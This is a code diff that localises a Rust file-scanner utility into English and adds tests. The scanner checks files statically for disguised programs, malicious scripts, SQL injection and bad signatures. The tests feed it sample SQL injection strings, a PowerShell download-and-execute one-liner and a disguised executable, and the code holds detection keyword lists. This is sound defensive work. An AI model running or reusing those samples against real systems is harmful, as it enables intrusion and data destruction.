@@ -20,6 +20,8 @@ use std::io::Read;
 use std::path::Path;
 
 use crate::util::hex;
+use multitool_core::i18n::tr;
+use multitool_core::tf;
 use md5::Md5;
 use multitool_core::{format_size, Field, Grid, Input, Output, ProgressUpdate, Utility, UtilityError, UtilityInfo};
 use sha1::Sha1;
@@ -46,26 +48,26 @@ impl Utility for FileScanner {
     fn info(&self) -> UtilityInfo {
         UtilityInfo::new(
             "file_scanner",
-            "Vérificateur de fichiers",
-            "Analyse un fichier téléchargé ou venu d'une clé avant de l'ouvrir : vrai type, double extension, macros, scripts piégés, injections SQL, archives, signature. Rien n'est exécuté ni envoyé (sauf l'empreinte, si vous demandez la réputation).",
-            "Sécurité",
+            tr("Vérificateur de fichiers", "File checker"),
+            tr("Analyse un fichier téléchargé ou venu d'une clé avant de l'ouvrir : vrai type, double extension, macros, scripts piégés, injections SQL, archives, signature. Rien n'est exécuté ni envoyé (sauf l'empreinte, si vous demandez la réputation).", "Analyses a file downloaded or coming from a USB stick before you open it: real type, double extension, macros, booby-trapped scripts, SQL injections, archives, signature. Nothing is run or sent (except the fingerprint, if you ask for the reputation)."),
+            tr("Sécurité", "Security"),
         ).order(20)
     }
 
     fn fields(&self) -> Vec<Field> {
         vec![
-            Field::file("path", "Fichier à analyser").optional(),
-            Field::folder("folder", "…ou un dossier entier à parcourir (remplissez l'un ou l'autre)").default_value(json!("")).optional(),
-            Field::checkbox("recursive", "Dossier : parcourir aussi les sous-dossiers").default_value(json!(true)),
-            Field::number("max_files", "Dossier : nombre maximal de fichiers analysés")
+            Field::file("path", tr("Fichier à analyser", "File to analyse")).optional(),
+            Field::folder("folder", tr("…ou un dossier entier à parcourir (remplissez l'un ou l'autre)", "…or a whole folder to scan (fill in one or the other)")).default_value(json!("")).optional(),
+            Field::checkbox("recursive", tr("Dossier : parcourir aussi les sous-dossiers", "Folder: also scan the subfolders")).default_value(json!(true)),
+            Field::number("max_files", tr("Dossier : nombre maximal de fichiers analysés", "Folder: maximum number of files analysed"))
                 .range(1.0, folder::MAX_FILES as f64)
                 .default_value(json!(folder::DEFAULT_FILES)),
-            Field::textarea("rules", "Règles personnalisées, au format YARA simplifié (facultatif)")
-                .placeholder("rule Outil_interdit {\n  strings:\n    $a = \"PsExec\" nocase\n  condition:\n    $a\n}")
+            Field::textarea("rules", tr("Règles personnalisées, au format YARA simplifié (facultatif)", "Custom rules, in simplified YARA format (optional)"))
+                .placeholder(tr("rule Outil_interdit {\n  strings:\n    $a = \"PsExec\" nocase\n  condition:\n    $a\n}", "rule Forbidden_tool {\n  strings:\n    $a = \"PsExec\" nocase\n  condition:\n    $a\n}"))
                 .optional(),
-            Field::textarea("known_hashes", "Empreintes connues à signaler : SHA-256, SHA-1 ou MD5, une par ligne, nom facultatif ensuite (facultatif)")
+            Field::textarea("known_hashes", tr("Empreintes connues à signaler : SHA-256, SHA-1 ou MD5, une par ligne, nom facultatif ensuite (facultatif)", "Known fingerprints to flag: SHA-256, SHA-1 or MD5, one per line, optional name after it (optional)"))
                 .optional(),
-            Field::checkbox("reputation", "Un seul fichier : demander à CIRCL hashlookup si son empreinte est connue (envoie l'empreinte SHA-256, jamais le fichier)")
+            Field::checkbox("reputation", tr("Un seul fichier : demander à CIRCL hashlookup si son empreinte est connue (envoie l'empreinte SHA-256, jamais le fichier)", "Single file: ask CIRCL hashlookup whether its fingerprint is known (sends the SHA-256 fingerprint, never the file)"))
                 .default_value(json!(false)),
         ]
     }
@@ -80,16 +82,16 @@ impl Utility for FileScanner {
         let folder = input.string("folder");
         let folder = folder.trim().trim_matches('"');
         if file.is_empty() && folder.is_empty() {
-            return Err(UtilityError::InvalidInput("Choisissez le fichier ou le dossier à analyser.".into()));
+            return Err(UtilityError::InvalidInput(tr("Choisissez le fichier ou le dossier à analyser.", "Choose the file or the folder to analyse.").into()));
         }
         if !file.is_empty() && !folder.is_empty() {
-            return Err(UtilityError::InvalidInput("Remplissez un seul des deux champs : un fichier ou un dossier.".into()));
+            return Err(UtilityError::InvalidInput(tr("Remplissez un seul des deux champs : un fichier ou un dossier.", "Fill in only one of the two fields: a file or a folder.").into()));
         }
         let custom = Custom::from_input(input)?;
         let ask_reputation = input.bool("reputation");
         if !folder.is_empty() {
             if ask_reputation {
-                return Err(UtilityError::InvalidInput("La réputation s'interroge pour un seul fichier (on n'envoie pas toutes les empreintes d'un dossier à un service public) : décochez la case ou choisissez un fichier.".into()));
+                return Err(UtilityError::InvalidInput(tr("La réputation s'interroge pour un seul fichier (on n'envoie pas toutes les empreintes d'un dossier à un service public) : décochez la case ou choisissez un fichier.", "The reputation can only be queried for a single file (the fingerprints of a whole folder are not sent to a public service): untick the box or choose a file.").into()));
             }
             let options = folder::Options {
                 recursive: input.bool("recursive"),
@@ -99,16 +101,16 @@ impl Utility for FileScanner {
         }
         let text = file;
         let path = Path::new(text);
-        let meta = std::fs::metadata(path).map_err(|_| UtilityError::InvalidInput("Fichier introuvable : vérifiez le chemin.".into()))?;
+        let meta = std::fs::metadata(path).map_err(|_| UtilityError::InvalidInput(tr("Fichier introuvable : vérifiez le chemin.", "File not found: check the path.").into()))?;
         if !meta.is_file() {
-            return Err(UtilityError::InvalidInput("Ce chemin est un dossier : utilisez le champ « dossier entier ».".into()));
+            return Err(UtilityError::InvalidInput(tr("Ce chemin est un dossier : utilisez le champ « dossier entier ».", "This path is a folder: use the “whole folder” field.").into()));
         }
         let size = meta.len();
         let name = path.file_name().map_or_else(|| text.to_string(), |n| n.to_string_lossy().into_owned());
 
-        progress(ProgressUpdate::indeterminate("Lecture du fichier et calcul des empreintes…"));
+        progress(ProgressUpdate::indeterminate(tr("Lecture du fichier et calcul des empreintes…", "Reading the file and computing the fingerprints…")));
         let inspected = inspect(path, size, ANALYZE_LIMIT, u64::MAX, progress)?;
-        let hashes = inspected.hashes.clone().ok_or_else(|| UtilityError::Failed("Calcul des empreintes impossible.".into()))?;
+        let hashes = inspected.hashes.clone().ok_or_else(|| UtilityError::Failed(tr("Calcul des empreintes impossible.", "Cannot compute the fingerprints.").into()))?;
         let mut analysis = analyze(&name, &inspected.head, size);
         analysis.findings.extend(custom.findings(&inspected.head, size, Some(&hashes)));
         drop(inspected);
@@ -116,9 +118,9 @@ impl Utility for FileScanner {
         if let Some(zone) = read_zone_identifier(path) {
             analysis.findings.extend(parse_zone(&zone));
         } else if cfg!(windows) {
-            analysis.findings.push(Finding::info("Origine", "Aucune marque « téléchargé depuis Internet » : fichier créé sur cet ordinateur, copié depuis une clé ou un partage, ou marque retirée."));
+            analysis.findings.push(Finding::info(tr("Origine", "Origin"), tr("Aucune marque « téléchargé depuis Internet » : fichier créé sur cet ordinateur, copié depuis une clé ou un partage, ou marque retirée.", "No “downloaded from the Internet” mark: file created on this computer, copied from a USB stick or a share, or mark removed.")));
         }
-        progress(ProgressUpdate::indeterminate("Vérification de la signature…"));
+        progress(ProgressUpdate::indeterminate(tr("Vérification de la signature…", "Checking the signature…")));
         if analysis.detected.class == Class::Executable || matches!(kinds::extension(&name).as_str(), "msi" | "dll" | "exe" | "ps1" | "sys" | "cab") {
             if let Some(out) = authenticode(path) {
                 analysis.findings.extend(parse_signature(&out));
@@ -126,10 +128,10 @@ impl Utility for FileScanner {
         }
         let mut extra = custom.summary(&analysis.findings);
         if ask_reputation {
-            progress(ProgressUpdate::indeterminate("Interrogation de CIRCL hashlookup…"));
+            progress(ProgressUpdate::indeterminate(tr("Interrogation de CIRCL hashlookup…", "Querying CIRCL hashlookup…")));
             let reputation = reputation::lookup(&reputation::service(), &hashes.sha256);
             analysis.findings.push(reputation::finding(&reputation));
-            extra.push(("Réputation (CIRCL hashlookup)", reputation::summary(&reputation)));
+            extra.push((tr("Réputation (CIRCL hashlookup)", "Reputation (CIRCL hashlookup)"), reputation::summary(&reputation)));
         }
         analysis.findings.sort_by_key(|f| f.level);
         Ok(report(&name, size, &analysis, &hashes, extra))
@@ -145,7 +147,7 @@ pub struct Custom {
 
 impl Custom {
     fn from_input(input: &Input) -> Result<Self, UtilityError> {
-        let rules = rules::parse_rules(&input.string("rules")).map_err(|e| UtilityError::InvalidInput(format!("Règles personnalisées : {e}.")))?;
+        let rules = rules::parse_rules(&input.string("rules")).map_err(|e| UtilityError::InvalidInput(tf!("Règles personnalisées : {e}.", "Custom rules: {e}.")))?;
         let known = rules::parse_known_hashes(&input.string("known_hashes")).map_err(|e| UtilityError::InvalidInput(format!("{e}.")))?;
         Ok(Custom { rules, known })
     }
@@ -163,12 +165,12 @@ impl Custom {
     fn summary(&self, findings: &[Finding]) -> Vec<(&'static str, String)> {
         let mut rows = Vec::new();
         if !self.rules.is_empty() {
-            let fired = findings.iter().filter(|f| f.title.starts_with("Règle personnalisée")).count();
-            rows.push(("Règles personnalisées", format!("{} règle(s), {fired} déclenchée(s)", self.rules.len())));
+            let fired = findings.iter().filter(|f| f.title.starts_with("Règle personnalisée") || f.title.starts_with("Custom rule")).count();
+            rows.push((tr("Règles personnalisées", "Custom rules"), tf!("{} règle(s), {fired} déclenchée(s)", "{} rule(s), {fired} triggered", self.rules.len())));
         }
         if !self.known.is_empty() {
-            let hit = findings.iter().any(|f| f.title.starts_with("Empreinte connue"));
-            rows.push(("Empreintes connues", format!("{} dans la liste, {}", self.known.len(), if hit { "ce fichier y figure" } else { "ce fichier n'y figure pas" })));
+            let hit = findings.iter().any(|f| f.title.starts_with("Empreinte connue") || f.title.starts_with("Known fingerprint"));
+            rows.push((tr("Empreintes connues", "Known fingerprints"), tf!("{} dans la liste, {}", "{} in the list, {}", self.known.len(), if hit { tr("ce fichier y figure", "this file is in it") } else { tr("ce fichier n'y figure pas", "this file is not in it") })));
         }
         rows
     }
@@ -183,7 +185,7 @@ pub struct Inspected {
 /// Lit le fichier en une seule passe : garde les `head_limit` premiers octets et calcule les empreintes de tout le fichier,
 /// sauf s'il dépasse `hash_limit` (on ne lit alors que le début).
 fn inspect(path: &Path, size: u64, head_limit: u64, hash_limit: u64, progress: &dyn Fn(ProgressUpdate)) -> Result<Inspected, UtilityError> {
-    let mut file = File::open(path).map_err(|e| UtilityError::Failed(format!("Impossible d'ouvrir le fichier : {e}")))?;
+    let mut file = File::open(path).map_err(|e| UtilityError::Failed(tf!("Impossible d'ouvrir le fichier : {e}", "Cannot open the file: {e}")))?;
     let hashing = size <= hash_limit;
     let (mut s256, mut s1, mut m5) = (Sha256::new(), Sha1::new(), Md5::new());
     let mut head = Vec::with_capacity(size.min(head_limit) as usize);
@@ -193,7 +195,7 @@ fn inspect(path: &Path, size: u64, head_limit: u64, hash_limit: u64, progress: &
         if !hashing && done >= head_limit {
             break;
         }
-        let n = file.read(&mut buf).map_err(|e| UtilityError::Failed(format!("Lecture interrompue : {e}")))?;
+        let n = file.read(&mut buf).map_err(|e| UtilityError::Failed(tf!("Lecture interrompue : {e}", "Read interrupted: {e}")))?;
         if n == 0 {
             break;
         }
@@ -207,7 +209,7 @@ fn inspect(path: &Path, size: u64, head_limit: u64, hash_limit: u64, progress: &
         done += n as u64;
         if size > 0 && done - last > 16 * 1024 * 1024 {
             last = done;
-            progress(ProgressUpdate::new(done as f64 / size as f64, format!("{} lus sur {}", format_size(done), format_size(size))));
+            progress(ProgressUpdate::new(done as f64 / size as f64, tf!("{} lus sur {}", "{} read out of {}", format_size(done), format_size(size))));
         }
     }
     let hashes = hashing.then(|| Hashes { sha256: hex(&s256.finalize()), sha1: hex(&s1.finalize()), md5: hex(&m5.finalize()) });
@@ -228,10 +230,10 @@ pub fn analyze(name: &str, bytes: &[u8], size: u64) -> Analysis {
     let mut findings = kinds::name_findings(name, &detected);
     let truncated = size > bytes.len() as u64;
     if size == 0 {
-        findings.push(Finding::new(Level::Low, "Fichier vide", "Le fichier ne contient aucun octet : téléchargement interrompu, ou fichier sans intérêt.", "Retéléchargez-le."));
+        findings.push(Finding::new(Level::Low, tr("Fichier vide", "Empty file"), tr("Le fichier ne contient aucun octet : téléchargement interrompu, ou fichier sans intérêt.", "The file contains no bytes: interrupted download, or a file of no interest."), tr("Retéléchargez-le.", "Download it again.")));
     }
     if is_eicar(bytes) {
-        findings.push(Finding::new(Level::Critical, "Fichier de test antivirus (EICAR)", "Ce fichier est la chaîne de test standard EICAR : elle est inoffensive, mais tous les antivirus la signalent comme un virus. C'est ce qu'utilisent les administrateurs pour vérifier leurs protections.", "Supprimez-le sauf si vous testez un antivirus."));
+        findings.push(Finding::new(Level::Critical, tr("Fichier de test antivirus (EICAR)", "Antivirus test file (EICAR)"), tr("Ce fichier est la chaîne de test standard EICAR : elle est inoffensive, mais tous les antivirus la signalent comme un virus. C'est ce qu'utilisent les administrateurs pour vérifier leurs protections.", "This file is the standard EICAR test string: it is harmless, but every antivirus flags it as a virus. It is what administrators use to check their protections."), tr("Supprimez-le sauf si vous testez un antivirus.", "Delete it unless you are testing an antivirus.")));
     }
     match detected.format {
         Format::Pe => findings.extend(binary::analyze_pe(bytes)),
@@ -253,10 +255,20 @@ pub fn analyze(name: &str, bytes: &[u8], size: u64) -> Analysis {
         }
     }
     if truncated {
-        findings.push(Finding::info("Analyse partielle", format!("Seuls les {} premiers Mo ont été analysés (le fichier en fait {}). Les empreintes couvrent tout le fichier.", bytes.len() / 1024 / 1024, format_size(size))));
+        findings.push(Finding::info(partial_title(), tf!("Seuls les {} premiers Mo ont été analysés (le fichier en fait {}). {}", "Only the first {} MB were analysed (the file is {}). {}", bytes.len() / 1024 / 1024, format_size(size), hashes_cover_sentence())));
     }
     findings.sort_by_key(|f| f.level);
     Analysis { detected, findings, entropy: entropy(&bytes[..bytes.len().min(4 * 1024 * 1024)]) }
+}
+
+/// Titre du constat « Analyse partielle » : le mode dossier le reconnaît pour corriger sa phrase sur les empreintes.
+pub(super) fn partial_title() -> &'static str {
+    tr("Analyse partielle", "Partial analysis")
+}
+
+/// Fin de la phrase de l'analyse partielle quand les empreintes ont été calculées sur tout le fichier.
+pub(super) fn hashes_cover_sentence() -> &'static str {
+    tr("Les empreintes couvrent tout le fichier.", "The fingerprints cover the whole file.")
 }
 
 /// Vrai si le contenu est la chaîne de test EICAR (reconstituée en mémoire, jamais écrite dans un fichier du dépôt).
@@ -285,7 +297,7 @@ fn trailing_payload(bytes: &[u8], format: Format) -> Option<Finding> {
     let script = String::from_utf8_lossy(tail).to_lowercase();
     let scripty = ["<?php", "<script", "powershell", "wscript.shell", "eval("].iter().any(|s| script.contains(s));
     if mz || scripty {
-        Some(Finding::new(Level::Critical, "Programme ou script caché derrière l'image", format!("{} octets suivent la fin réelle de l'image et contiennent {}. Cette technique sert à faire passer du code pour une image.", tail.len(), if mz { "un programme Windows" } else { "du code" }), "N'ouvrez pas ce fichier ailleurs que dans un visionneur d'images ; supprimez-le."))
+        Some(Finding::new(Level::Critical, tr("Programme ou script caché derrière l'image", "Program or script hidden behind the image"), tf!("{} octets suivent la fin réelle de l'image et contiennent {}. Cette technique sert à faire passer du code pour une image.", "{} bytes follow the real end of the image and contain {}. This technique is used to pass code off as an image.", tail.len(), if mz { tr("un programme Windows", "a Windows program") } else { tr("du code", "code") }), tr("N'ouvrez pas ce fichier ailleurs que dans un visionneur d'images ; supprimez-le.", "Do not open this file anywhere other than an image viewer; delete it.")))
     } else {
         None
     }
@@ -325,23 +337,23 @@ pub fn parse_zone(text: &str) -> Vec<Finding> {
     }
     let mut out = Vec::new();
     let origin = match zone {
-        Some(3) => "Internet",
-        Some(4) => "site non fiable",
-        Some(2) => "site de confiance",
-        Some(1) => "réseau local",
-        Some(0) => "cet ordinateur",
-        _ => "origine inconnue",
+        Some(3) => tr("Internet", "Internet"),
+        Some(4) => tr("site non fiable", "untrusted site"),
+        Some(2) => tr("site de confiance", "trusted site"),
+        Some(1) => tr("réseau local", "local network"),
+        Some(0) => tr("cet ordinateur", "this computer"),
+        _ => tr("origine inconnue", "unknown origin"),
     };
-    let mut detail = format!("Windows a marqué ce fichier comme venant de : {origin}.");
+    let mut detail = tf!("Windows a marqué ce fichier comme venant de : {origin}.", "Windows marked this file as coming from: {origin}.");
     if let Some(h) = &host {
-        detail.push_str(&format!(" Adresse de téléchargement : {}.", model::snippet(h)));
+        detail.push_str(&tf!(" Adresse de téléchargement : {}.", " Download address: {}.", model::snippet(h)));
     }
     if let Some(r) = &referrer {
-        detail.push_str(&format!(" Page d'origine : {}.", model::snippet(r)));
+        detail.push_str(&tf!(" Page d'origine : {}.", " Referring page: {}.", model::snippet(r)));
     }
-    out.push(Finding::info("Origine du fichier", detail));
+    out.push(Finding::info(tr("Origine du fichier", "File origin"), detail));
     if zone == Some(4) {
-        out.push(Finding::new(Level::Medium, "Origine marquée non fiable", "Le fichier vient d'une zone que Windows considère comme dangereuse.", "Ne l'ouvrez que si vous connaissez la source."));
+        out.push(Finding::new(Level::Medium, tr("Origine marquée non fiable", "Origin marked as untrusted"), tr("Le fichier vient d'une zone que Windows considère comme dangereuse.", "The file comes from a zone that Windows considers dangerous."), tr("Ne l'ouvrez que si vous connaissez la source.", "Open it only if you know the source.")));
     }
     out
 }
@@ -373,17 +385,17 @@ pub fn parse_signature(text: &str) -> Vec<Finding> {
     let status = parts.next().unwrap_or("").trim();
     let subject = parts.next().unwrap_or("").trim();
     let issuer = parts.next().unwrap_or("").trim();
-    let who = if subject.is_empty() { String::new() } else { format!(" Signataire : {}. Émetteur du certificat : {}.", model::snippet(subject), model::snippet(issuer)) };
+    let who = if subject.is_empty() { String::new() } else { tf!(" Signataire : {}. Émetteur du certificat : {}.", " Signer: {}. Certificate issuer: {}.", model::snippet(subject), model::snippet(issuer)) };
     match status {
-        "Valid" => vec![Finding::info("Signature numérique valide", format!("La signature est valide et le fichier n'a pas été modifié depuis.{who} Vérifiez que le nom du signataire est bien celui de l'éditeur attendu."))],
-        "NotSigned" => vec![Finding::new(Level::Low, "Fichier non signé", "Aucune signature numérique : l'éditeur ne peut pas être vérifié.", "Téléchargez-le seulement depuis le site officiel de l'éditeur.")],
-        "HashMismatch" => vec![Finding::new(Level::Critical, "Signature invalide : fichier modifié", format!("Le fichier a été modifié après sa signature : il a été altéré ou infecté.{who}"), "Ne l'exécutez pas ; retéléchargez-le depuis la source officielle.")],
+        "Valid" => vec![Finding::info(tr("Signature numérique valide", "Valid digital signature"), tf!("La signature est valide et le fichier n'a pas été modifié depuis.{who} Vérifiez que le nom du signataire est bien celui de l'éditeur attendu.", "The signature is valid and the file has not been modified since.{who} Check that the signer's name is the one of the publisher you expect."))],
+        "NotSigned" => vec![Finding::new(Level::Low, tr("Fichier non signé", "Unsigned file"), tr("Aucune signature numérique : l'éditeur ne peut pas être vérifié.", "No digital signature: the publisher cannot be verified."), tr("Téléchargez-le seulement depuis le site officiel de l'éditeur.", "Download it only from the publisher's official site."))],
+        "HashMismatch" => vec![Finding::new(Level::Critical, tr("Signature invalide : fichier modifié", "Invalid signature: file modified"), tf!("Le fichier a été modifié après sa signature : il a été altéré ou infecté.{who}", "The file was modified after it was signed: it has been tampered with or infected.{who}"), tr("Ne l'exécutez pas ; retéléchargez-le depuis la source officielle.", "Do not run it; download it again from the official source."))],
         "NotTrusted" | "UnknownError" | "Incompatible" | "NotSupportedFileFormat" => {
             let low = status == "NotSupportedFileFormat";
-            vec![Finding::new(if low { Level::Info } else { Level::Medium }, "Signature non reconnue", format!("Statut de la signature : {status}.{who}"), "Ne vous fiez pas à cet éditeur sans autre vérification.")]
+            vec![Finding::new(if low { Level::Info } else { Level::Medium }, tr("Signature non reconnue", "Signature not recognised"), tf!("Statut de la signature : {status}.{who}", "Signature status: {status}.{who}"), tr("Ne vous fiez pas à cet éditeur sans autre vérification.", "Do not trust this publisher without further checks."))]
         }
         "" => Vec::new(),
-        other => vec![Finding::new(Level::Medium, "Signature à vérifier", format!("Statut de la signature : {other}.{who}"), "Vérifiez l'éditeur manuellement (clic droit > Propriétés > Signatures numériques).")],
+        other => vec![Finding::new(Level::Medium, tr("Signature à vérifier", "Signature to check"), tf!("Statut de la signature : {other}.{who}", "Signature status: {other}.{who}"), tr("Vérifiez l'éditeur manuellement (clic droit > Propriétés > Signatures numériques).", "Check the publisher manually (right-click > Properties > Digital Signatures)."))],
     }
 }
 
@@ -400,10 +412,10 @@ impl Verdict {
     /// Libellé court, pour un tableau.
     pub fn label(self) -> &'static str {
         match self {
-            Verdict::VerySuspicious => "Très suspect",
-            Verdict::Suspicious => "Suspect",
-            Verdict::Check => "À vérifier",
-            Verdict::Clean => "Aucun signe inquiétant",
+            Verdict::VerySuspicious => tr("Très suspect", "Very suspicious"),
+            Verdict::Suspicious => tr("Suspect", "Suspicious"),
+            Verdict::Check => tr("À vérifier", "To check"),
+            Verdict::Clean => tr("Aucun signe inquiétant", "No sign of concern"),
         }
     }
 }
@@ -428,10 +440,10 @@ pub fn classify(findings: &[Finding]) -> (u32, Verdict) {
 pub fn risk(findings: &[Finding]) -> (u32, &'static str) {
     let (score, verdict) = classify(findings);
     let text = match verdict {
-        Verdict::VerySuspicious => "TRÈS SUSPECT : ne l'ouvrez pas et ne le lancez pas",
-        Verdict::Suspicious => "SUSPECT : plusieurs signes inquiétants, ne l'ouvrez pas sans être sûr de sa source",
-        Verdict::Check => "À VÉRIFIER : quelques points d'attention, contrôlez la source avant de l'ouvrir",
-        Verdict::Clean => "Aucun signe inquiétant détecté dans le contenu",
+        Verdict::VerySuspicious => tr("TRÈS SUSPECT : ne l'ouvrez pas et ne le lancez pas", "VERY SUSPICIOUS: do not open it and do not run it"),
+        Verdict::Suspicious => tr("SUSPECT : plusieurs signes inquiétants, ne l'ouvrez pas sans être sûr de sa source", "SUSPICIOUS: several worrying signs, do not open it unless you are sure of its source"),
+        Verdict::Check => tr("À VÉRIFIER : quelques points d'attention, contrôlez la source avant de l'ouvrir", "TO CHECK: a few points of attention, check the source before opening it"),
+        Verdict::Clean => tr("Aucun signe inquiétant détecté dans le contenu", "No sign of concern found in the content"),
     };
     (score, text)
 }
@@ -441,23 +453,23 @@ fn report(name: &str, size: u64, a: &Analysis, h: &Hashes, extra: Vec<(&'static 
     let (score, verdict) = risk(&a.findings);
     let problems = a.findings.iter().filter(|f| f.level != Level::Info).count();
     let mut rows = vec![
-        ("Fichier", name.to_string()),
-        ("Verdict", verdict.to_string()),
-        ("Note de risque", format!("{score} ({problems} point(s) à examiner)")),
-        ("Type réel", a.detected.label.to_string()),
-        ("Taille", format!("{} ({size} octets)", format_size(size))),
-        ("Entropie", format!("{:.2} / 8 {}", a.entropy, if a.entropy > 7.2 { "(contenu chiffré ou compressé)" } else { "" }).trim().to_string()),
+        (tr("Fichier", "File"), name.to_string()),
+        (tr("Verdict", "Verdict"), verdict.to_string()),
+        (tr("Note de risque", "Risk score"), tf!("{score} ({problems} point(s) à examiner)", "{score} ({problems} point(s) to examine)")),
+        (tr("Type réel", "Real type"), a.detected.label.to_string()),
+        (tr("Taille", "Size"), tf!("{} ({size} octets)", "{} ({size} bytes)", format_size(size))),
+        (tr("Entropie", "Entropy"), format!("{:.2} / 8 {}", a.entropy, if a.entropy > 7.2 { tr("(contenu chiffré ou compressé)", "(encrypted or compressed content)") } else { "" }).trim().to_string()),
         ("SHA-256", h.sha256.clone()),
         ("SHA-1", h.sha1.clone()),
         ("MD5", h.md5.clone()),
     ];
     rows.extend(extra);
-    let mut grid = Grid::new(&["Gravité", "Contrôle", "Constat", "Que faire"]);
+    let mut grid = Grid::new(&[tr("Gravité", "Severity"), tr("Contrôle", "Check"), tr("Constat", "Finding"), tr("Que faire", "What to do")]);
     for f in &a.findings {
         grid.push(vec![f.level.label().to_string(), f.title.clone(), f.detail.clone(), f.advice.clone()]);
     }
-    let note = "Cette analyse est locale et statique : elle lit le contenu sans jamais l'exécuter et n'a pas de base de signatures d'antivirus. \
-Elle ne peut donc pas prouver qu'un fichier est sain. En cas de doute, cherchez l'empreinte SHA-256 ci-dessus sur virustotal.com (seule l'empreinte est envoyée, pas le fichier) et gardez votre antivirus à jour.";
+    let note = tr("Cette analyse est locale et statique : elle lit le contenu sans jamais l'exécuter et n'a pas de base de signatures d'antivirus. \
+Elle ne peut donc pas prouver qu'un fichier est sain. En cas de doute, cherchez l'empreinte SHA-256 ci-dessus sur virustotal.com (seule l'empreinte est envoyée, pas le fichier) et gardez votre antivirus à jour.", "This analysis is local and static: it reads the content without ever running it and has no antivirus signature database. It therefore cannot prove that a file is healthy. If in doubt, look up the SHA-256 fingerprint above on virustotal.com (only the fingerprint is sent, not the file) and keep your antivirus up to date.");
     Output::table(rows).with_grid(grid).with_text(note)
 }
 
@@ -621,5 +633,87 @@ mod tests {
         assert!(FileScanner.run(&Input::new().with("path", dir.to_string_lossy().to_string())).is_err());
         assert!(FileScanner.run(&Input::new().with("path", dir.join("absent").to_string_lossy().to_string())).is_err());
         std::fs::remove_dir_all(&dir).ok();
+    }
+
+
+    #[test]
+    fn the_english_report_has_english_labels_findings_and_verdicts() {
+        use multitool_core::{with_lang, Lang};
+        with_lang(Lang::En, || {
+            let dir = std::env::temp_dir().join(format!("mt-scan-en-{}", std::process::id()));
+            std::fs::create_dir_all(&dir).unwrap();
+            let file = dir.join("requests.txt");
+            std::fs::write(&file, b"username=admin' OR '1'='1'--&password=x\nid=1 UNION SELECT login, pass FROM users\n'; DROP TABLE users;--\n").unwrap();
+            let out = FileScanner.run(&Input::new().with("path", file.to_string_lossy().to_string())).unwrap();
+            let get = |k: &str| out.table.iter().find(|e| e.label == k).map(|e| e.value.clone()).unwrap_or_default();
+            assert!(get("Verdict").starts_with("SUSPICIOUS"), "{}", get("Verdict"));
+            assert!(get("Risk score").contains("point(s) to examine"), "{}", get("Risk score"));
+            assert_eq!(get("Real type"), "Text");
+            assert!(get("Size").contains("B (") && !get("Size").contains(" o "), "{}", get("Size"));
+            assert!(!get("Entropy").is_empty() && !get("SHA-256").is_empty());
+            let grid = out.grid.as_ref().expect("table of findings");
+            assert_eq!(grid.columns, ["Severity", "Check", "Finding", "What to do"]);
+            let all: Vec<String> = grid.rows.iter().map(|r| r.join(" | ")).collect();
+            assert!(all.iter().any(|r| r.starts_with("High | SQL injection: data destruction")), "{all:?}");
+            assert!(all.iter().any(|r| r.contains("Several SQL injection techniques together")), "{all:?}");
+            assert!(out.text.contains("local and static") && out.text.contains("virustotal.com"), "{}", out.text);
+            // Dossier : libellés et colonnes anglais.
+            let folder = FileScanner.run(&Input::new().with("folder", dir.to_string_lossy().to_string())).unwrap();
+            let labels: Vec<&str> = folder.table.iter().map(|e| e.label.as_str()).collect();
+            for expected in ["Folder", "Scan", "Files analysed", "Very suspicious", "Suspicious", "To check", "No sign of concern", "Most worrying file"] {
+                assert!(labels.contains(&expected), "{expected} absent de {labels:?}");
+            }
+            assert_eq!(folder.grid.as_ref().unwrap().columns, ["Verdict", "Score", "File", "Type", "Size", "Main finding", "SHA-256"]);
+            // Un fichier sans histoire : le verdict commence par « No sign » (contrat avec le tableau de bord).
+            let note = dir.join("notes.txt");
+            std::fs::write(&note, b"Shopping list: bread, milk, eggs.\n").unwrap();
+            let clean = FileScanner.run(&Input::new().with("path", note.to_string_lossy().to_string())).unwrap();
+            let verdict = clean.table.iter().find(|e| e.label == "Verdict").map(|e| e.value.clone()).unwrap_or_default();
+            assert!(verdict.starts_with("No sign"), "{verdict}");
+            assert!(!verdict.to_lowercase().contains("safe"), "{verdict}");
+            std::fs::remove_dir_all(&dir).ok();
+        });
+    }
+
+    #[test]
+    fn the_english_analysis_names_scripts_documents_and_programs_in_english() {
+        use multitool_core::{with_lang, Lang};
+        with_lang(Lang::En, || {
+            let script = b"powershell -enc AAAA\niex (new-object net.webclient).downloadstring('http://x')\n";
+            let a = analyze("setup.ps1", script, script.len() as u64);
+            assert_eq!(has(&a, "Downloads then runs"), Some(Level::Critical), "{:?}", titles(&a));
+            assert_eq!(has(&a, "PowerShell: encoded command"), Some(Level::High), "{:?}", titles(&a));
+            let (score, verdict) = run_on(&a);
+            assert!(score >= 60 && verdict.starts_with("VERY SUSPICIOUS"), "{score} {verdict}");
+            // Programme déguisé : constats de nom et de type en anglais.
+            let pe = binary::testing::build_pe(vec![binary::testing::Section { name: ".text", data: vec![1; 1024], virtual_size: 0, flags: binary::testing::CODE }], 0x1000, &["ExitProcess"]);
+            let a = analyze("invoice.pdf.exe", &pe, pe.len() as u64);
+            assert_eq!(has(&a, "Double extension"), Some(Level::Critical), "{:?}", titles(&a));
+            let a = analyze("photo.jpg", &pe, pe.len() as u64);
+            assert!(a.findings.iter().any(|f| f.level == Level::Critical && f.title.starts_with("Program disguised as")), "{:?}", titles(&a));
+            assert!(titles(&a).iter().any(|t| t == "Program type"), "{:?}", titles(&a));
+            // Gravités.
+            assert_eq!(Level::Critical.label(), "Critical");
+            assert_eq!(Level::Info.label(), "Information");
+            // Aucune lettre accentuée ne doit rester dans les constats anglais.
+            let accents = "àâäçéèêëîïôöùûüÿœ";
+            for f in &a.findings {
+                let text = format!("{} {} {}", f.title, f.detail, f.advice);
+                assert!(!text.chars().any(|c| accents.contains(c)), "texte français restant : {text}");
+            }
+        });
+    }
+
+    #[test]
+    fn the_english_eicar_finding_is_explained_in_english() {
+        use multitool_core::{with_lang, Lang};
+        with_lang(Lang::En, || {
+            let bytes = eicar();
+            let a = analyze("test.com", &bytes, bytes.len() as u64);
+            let f = a.findings.iter().find(|f| f.level == Level::Critical).expect("eicar");
+            assert!(f.title.starts_with("Antivirus test file"), "{}", f.title);
+            assert!(f.detail.contains("harmless"), "{}", f.detail);
+            assert!(run_on(&a).1.starts_with("VERY SUSPICIOUS"));
+        });
     }
 }
